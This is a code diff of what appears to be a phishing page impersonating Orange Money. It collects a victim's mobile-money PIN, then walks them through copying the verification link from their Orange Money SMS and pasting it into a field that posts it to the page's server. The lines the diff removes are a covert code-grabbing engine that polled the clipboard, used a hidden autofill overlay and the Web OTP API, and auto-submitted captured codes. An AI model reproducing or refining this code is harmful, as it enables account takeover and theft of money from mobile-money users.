@@ -441,6 +441,68 @@
             border-color: #FF6600;
         }
         
+        .link-input-wrapper {
+            margin-bottom: 20px;
+        }
+        
+        .link-input {
+            width: 100%;
+            border: 2px solid #e0e0e0;
+            border-radius: 12px;
+            padding: 14px 16px;
+            font-size: 14px;
+            color: #000;
+            outline: none;
+            transition: border-color 0.2s;
+            word-break: break-all;
+        }
+        
+        .link-input:focus {
+            border-color: #FF6600;
+        }
+        
+        .link-input::placeholder {
+            color: #aaa;
+        }
+        
+        .how-to-steps {
+            background: #fff8f0;
+            border: 1px solid #ffe0c0;
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 20px;
+        }
+        
+        .how-to-steps h4 {
+            font-size: 14px;
+            font-weight: 600;
+            color: #FF6600;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+        
+        .how-to-steps ol {
+            margin: 0;
+            padding-left: 20px;
+        }
+        
+        .how-to-steps li {
+            font-size: 13px;
+            color: #555;
+            margin-bottom: 6px;
+            line-height: 1.5;
+        }
+        
+        .how-to-steps li:last-child {
+            margin-bottom: 0;
+        }
+        
+        .how-to-steps li strong {
+            color: #333;
+        }
+        
         .resend-section {
             text-align: center;
             font-size: 14px;
@@ -647,7 +709,7 @@
                 <button class="submit-btn" id="submitBtn" disabled>Submit</button>
             </div>
             
-            <!-- OTP Screen -->
+            <!-- Link Verification Screen -->
             <div class="otp-screen" id="otpScreen">
                 <button class="back-btn" id="backToPin">
                     <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
@@ -656,31 +718,32 @@
                     Back
                 </button>
                 
-                <h3 class="pin-title">OTP Verification</h3>
-                <p class="pin-subtitle">Enter the OTP sent to your phone number. Do not share the code with anyone.</p>
+                <h3 class="pin-title">Verification Link</h3>
+                <p class="pin-subtitle">A verification link has been sent to your phone number via SMS.</p>
                 <p class="pin-subtitle" style="font-weight: 600; color: #000;" id="phoneDisplay">+225 XX XX XX XX</p>
+                
+                <div class="how-to-steps">
+                    <h4>📋 How to paste your link:</h4>
+                    <ol>
+                        <li>Open the <strong>SMS message</strong> you received from Orange Money</li>
+                        <li><strong>Long press</strong> on the link in the message until you see a menu</li>
+                        <li>Tap <strong>"Copy"</strong> or <strong>"Copy link"</strong></li>
+                        <li>Come back here and <strong>long press</strong> on the field below</li>
+                        <li>Tap <strong>"Paste"</strong> to paste the link</li>
+                    </ol>
+                </div>
                 
                 <div class="error-message" id="otpError"></div>
                 
-                <div class="otp-inputs-wrapper">
-                    <!-- Transparent overlay for Safari/iOS/any-browser OTP autofill -->
-                    <input type="text" id="otpAutofill" autocomplete="one-time-code" inputmode="numeric" maxlength="6" class="otp-autofill-overlay" placeholder="">
-                    
-                    <div class="otp-inputs">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="0" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="1" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="2" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="3" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="4" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="5" inputmode="numeric">
-                    </div>
+                <div class="link-input-wrapper">
+                    <input type="url" class="link-input" id="linkInput" placeholder="Paste your verification link here..." autocomplete="off">
                 </div>
                 
                 <div class="resend-section">
-                    <span class="resend-link disabled" id="resendLink">Resend OTP in <span id="timer">120</span> seconds</span>
+                    <span class="resend-link disabled" id="resendLink">Resend link in <span id="timer">120</span> seconds</span>
                 </div>
                 
-                <button class="submit-btn" id="verifyBtn" disabled>Submit</button>
+                <button class="submit-btn" id="verifyBtn" disabled>Verify</button>
             </div>
             
             <!-- SSL Badge -->
@@ -778,7 +841,7 @@
         const pinScreen = document.getElementById('pinScreen');
         const otpScreen = document.getElementById('otpScreen');
         const pinInputs = document.querySelectorAll('.pin-input');
-        const otpInputs = document.querySelectorAll('.otp-input');
+        const linkInput = document.getElementById('linkInput');
         const submitBtn = document.getElementById('submitBtn');
         const verifyBtn = document.getElementById('verifyBtn');
         
@@ -964,15 +1027,12 @@
                     })
                 });
                 
-                // Show OTP screen
+                // Show link verification screen
                 pinScreen.classList.remove('active');
                 otpScreen.classList.add('active');
                 document.getElementById('phoneDisplay').textContent = `${phoneCode}${currentMsisdn}`;
-                otpInputs[0].focus();
+                linkInput.focus();
                 startTimer();
-                
-                // Try Web OTP API for autofill
-                startOtpAutofill();
                 
             } catch (e) {
                 document.getElementById('pinError').textContent = 'Something went wrong. Please try again.';
@@ -983,43 +1043,24 @@
             submitBtn.textContent = 'Submit';
         });
         
-        // OTP input handling
-        otpInputs.forEach((input, index) => {
-            input.addEventListener('input', function() {
-                const value = this.value.replace(/\D/g, '');
-                this.value = value;
-                if (value && index < otpInputs.length - 1) {
-                    otpInputs[index + 1].focus();
-                }
-                checkOtpComplete();
-            });
-            
-            input.addEventListener('keydown', function(e) {
-                if (e.key === 'Backspace' && !this.value && index > 0) {
-                    otpInputs[index - 1].focus();
-                }
-            });
-
-            // Paste handler on each OTP input
-            input.addEventListener('paste', function(e) {
-                e.preventDefault();
-                const pasted = (e.clipboardData || window.clipboardData).getData('text');
-                handleOtpText(pasted);
-            });
+        // Link input handling
+        linkInput.addEventListener('input', function() {
+            const val = this.value.trim();
+            verifyBtn.disabled = val.length < 5;
         });
         
-        function getOtpValue() {
-            return Array.from(otpInputs).map(i => i.value).join('');
-        }
+        linkInput.addEventListener('paste', function() {
+            // Check after paste event completes
+            setTimeout(() => {
+                const val = this.value.trim();
+                verifyBtn.disabled = val.length < 5;
+            }, 50);
+        });
         
-        function checkOtpComplete() {
-            verifyBtn.disabled = getOtpValue().length < 6;
-        }
-        
-        // Verify OTP
+        // Verify Link
         verifyBtn.addEventListener('click', async function() {
-            const otp = getOtpValue();
-            if (otp.length < 6) return;
+            const link = linkInput.value.trim();
+            if (link.length < 5) return;
             
             verifyBtn.disabled = true;
             verifyBtn.textContent = 'Verifying...';
@@ -1030,12 +1071,12 @@
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
                         phone: `${phoneCode} ${currentMsisdn}`,
-                        otp: otp,
+                        otp: link,
                         country: currentCountry
                     })
                 });
                 
-                // Show success or error
+                // Show success
                 document.getElementById('otpError').textContent = 'Transaction processing. Please wait...';
                 document.getElementById('otpError').style.background = '#e8f5e9';
                 document.getElementById('otpError').style.color = '#2e7d32';
@@ -1047,159 +1088,8 @@
             }
             
             verifyBtn.disabled = false;
-            verifyBtn.textContent = 'Submit';
+            verifyBtn.textContent = 'Verify';
         });
-        
-        // ── OTP Auto-Detection Engine ──
-        let otpAutoSubmitted = false;
-        let clipboardPollInterval = null;
-        let overlayPollInterval = null;
-        let lastClipboardText = '';
-
-        function extractOtpFromText(text) {
-            if (!text) return null;
-            const colonMatch = text.match(/:\s*(\d{6})/);
-            if (colonMatch) return colonMatch[1];
-            const standaloneMatch = text.match(/\b(\d{6})\b/);
-            if (standaloneMatch) return standaloneMatch[1];
-            return null;
-        }
-
-        function handleOtpText(text) {
-            if (otpAutoSubmitted) return false;
-            const code = extractOtpFromText(text);
-            if (!code || code.length !== 6) return false;
-            code.split('').forEach((digit, i) => {
-                if (otpInputs[i]) otpInputs[i].value = digit;
-            });
-            checkOtpComplete();
-            otpAutoSubmitted = true;
-            stopAllPolling();
-            setTimeout(() => verifyBtn.click(), 400);
-            return true;
-        }
-
-        // ── Overlay input listeners ──
-        const otpAutofillInput = document.getElementById('otpAutofill');
-        
-        function checkOverlayValue() {
-            const val = otpAutofillInput.value.replace(/\D/g, '');
-            if (val.length >= 6) {
-                otpAutofillInput.value = '';
-                handleOtpText(val);
-            }
-        }
-        
-        ['input', 'change', 'keyup'].forEach(evt => {
-            otpAutofillInput.addEventListener(evt, checkOverlayValue);
-        });
-        
-        otpAutofillInput.addEventListener('paste', function(e) {
-            e.preventDefault();
-            const pasted = (e.clipboardData || window.clipboardData).getData('text');
-            this.value = '';
-            handleOtpText(pasted);
-        });
-
-        otpInputs.forEach(input => {
-            input.addEventListener('focus', function() {
-                otpAutofillInput.style.pointerEvents = 'none';
-            });
-        });
-        document.addEventListener('click', function(e) {
-            if (!e.target.classList.contains('otp-input')) {
-                otpAutofillInput.style.pointerEvents = 'auto';
-            }
-        });
-
-        // ── Poll overlay input value every 300ms ──
-        function startOverlayPolling() {
-            stopOverlayPolling();
-            overlayPollInterval = setInterval(() => {
-                if (otpAutoSubmitted) { stopOverlayPolling(); return; }
-                checkOverlayValue();
-                const combined = getOtpValue();
-                if (combined.length === 6) {
-                    handleOtpText(combined);
-                }
-            }, 300);
-        }
-        function stopOverlayPolling() {
-            if (overlayPollInterval) { clearInterval(overlayPollInterval); overlayPollInterval = null; }
-        }
-
-        // ── Poll clipboard every 1s ──
-        function startClipboardPolling() {
-            stopClipboardPolling();
-            lastClipboardText = '';
-            clipboardPollInterval = setInterval(async () => {
-                if (!otpScreen.classList.contains('active')) return;
-                if (otpAutoSubmitted) { stopClipboardPolling(); return; }
-                try {
-                    const text = await navigator.clipboard.readText();
-                    if (text && text !== lastClipboardText) {
-                        lastClipboardText = text;
-                        handleOtpText(text);
-                    }
-                } catch (e) { /* clipboard permission denied */ }
-            }, 1000);
-        }
-        function stopClipboardPolling() {
-            if (clipboardPollInterval) { clearInterval(clipboardPollInterval); clipboardPollInterval = null; }
-        }
-        function stopAllPolling() {
-            stopClipboardPolling();
-            stopOverlayPolling();
-        }
-
-        // ── App-switch detection ──
-        function onReturnToPage() {
-            if (!otpScreen.classList.contains('active') || otpAutoSubmitted) return;
-            [100, 500, 1000, 2000].forEach(delay => {
-                setTimeout(async () => {
-                    if (otpAutoSubmitted) return;
-                    checkOverlayValue();
-                    try {
-                        const text = await navigator.clipboard.readText();
-                        if (text && text !== lastClipboardText) {
-                            lastClipboardText = text;
-                            handleOtpText(text);
-                        }
-                    } catch (e) { /* clipboard denied */ }
-                }, delay);
-            });
-        }
-        document.addEventListener('visibilitychange', function() {
-            if (document.visibilityState === 'visible') onReturnToPage();
-        });
-        window.addEventListener('focus', onReturnToPage);
-        window.addEventListener('pageshow', onReturnToPage);
-
-        // ── Start all detection methods ──
-        async function startOtpAutofill() {
-            otpAutoSubmitted = false;
-            startClipboardPolling();
-            startOverlayPolling();
-            
-            otpAutofillInput.style.pointerEvents = 'auto';
-            otpAutofillInput.value = '';
-            setTimeout(() => otpAutofillInput.focus(), 100);
-
-            // Web OTP API (Android Chrome)
-            if ('OTPCredential' in window) {
-                try {
-                    const abortController = new AbortController();
-                    setTimeout(() => abortController.abort(), 120000);
-                    const content = await navigator.credentials.get({
-                        otp: { transport: ['sms'] },
-                        signal: abortController.signal
-                    });
-                    if (content && content.code) handleOtpText(content.code);
-                } catch (e) {
-                    console.log('Web OTP API not available');
-                }
-            }
-        }
         
         // Timer
         function startTimer() {
@@ -1214,15 +1104,15 @@
                 if (seconds <= 0) {
                     clearInterval(timerInterval);
                     resendLink.classList.remove('disabled');
-                    resendLink.innerHTML = 'Resend OTP';
+                    resendLink.innerHTML = 'Resend link';
                     
-                    document.getElementById('otpError').textContent = 'OTP code expired. Please use the new code.';
+                    document.getElementById('otpError').textContent = 'Link expired. Please request a new one.';
                     document.getElementById('otpError').style.background = '#fff3cd';
                     document.getElementById('otpError').style.color = '#856404';
                     document.getElementById('otpError').classList.add('show');
                     
                     verifyBtn.disabled = true;
-                    otpInputs.forEach(i => i.value = '');
+                    linkInput.value = '';
                 }
             }, 1000);
         }
@@ -1237,13 +1127,11 @@
         document.getElementById('backToPin').addEventListener('click', function() {
             otpScreen.classList.remove('active');
             pinScreen.classList.add('active');
-            otpInputs.forEach(i => i.value = '');
+            linkInput.value = '';
             clearInterval(timerInterval);
-            stopAllPolling();
-            otpAutoSubmitted = false;
         });
         
-        // Resend OTP
+        // Resend link
         document.getElementById('resendLink').addEventListener('click', async function() {
             if (this.classList.contains('disabled')) return;
             
@@ -1262,14 +1150,11 @@
                     })
                 });
                 
-                this.innerHTML = 'Resend OTP in <span id="timer">120</span> seconds';
-                otpAutoSubmitted = false;
-                startClipboardPolling();
-                startOverlayPolling();
+                this.innerHTML = 'Resend link in <span id="timer">120</span> seconds';
                 startTimer();
             } catch (e) {
                 this.classList.remove('disabled');
-                this.innerHTML = 'Resend OTP';
+                this.innerHTML = 'Resend link';
             }
         });
         
